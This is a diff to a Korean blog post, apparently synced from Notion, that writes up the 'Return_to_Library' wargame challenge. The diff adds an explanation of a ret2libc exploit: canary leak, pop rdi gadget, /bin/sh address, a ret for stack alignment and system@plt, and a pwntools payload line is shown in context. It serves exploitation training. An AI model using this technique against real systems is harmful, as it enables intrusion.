@@ -1,7 +1,7 @@
 ---
 title: "Return_to_Library"
 date: 2026-12-04
-summary: "Re"
+summary: "Return_to_Library 문제 풀이"
 tags: ["Wargame"]
 updated: 2026-12-04
 # 이 파일은 Notion 에서 만들어졌습니다. 직접 고치면 다음 동기화에 덮입니다.
@@ -42,9 +42,8 @@ payload = (b'A'*0x38)+leaked+(b'A'*0x8)+pop_rdi_ret+binsh+ret+system
 p.sendline(payload)
 p.interactive()
 ```
-따라서 버퍼를 채우는 패딩 값과, 릭한 카나리 값, rbp 패딩, “/bin/sh”을 rdi에 넣는 pop rdi; ret 어셈블리 코드의 주소, “/bin/sh” 문자열 주소
+따라서 버퍼를 채우는 패딩 값과, 릭한 카나리 값, rbp 패딩, “/bin/sh”을 rdi에 넣는 pop rdi; ret 어셈블리 코드의 주소, “/bin/sh” 문자열 주소, system 호출 시에 16단위 바이트로 패딩을 해야 하기에 현재 8바이트로 나누어 떨어져 16바이트 패딩을 위한 ret 코드 주소와 호출할 system@plt 주소를 페이로드로 만들고, 해당 코드를 실행시키면
 ![](7ab0c93cf6.png)
-<empty-block/>
-<empty-block/>
+플래그를 얻을 수 있다.
 # Notes
-<empty-block/>
+NX가 켜져 있어 쉘 코드 실행이 되지 않더라도, 라이브러리 함수를 이용하여 bof만 되어도 plt가 있으면 호출이 가능하다.
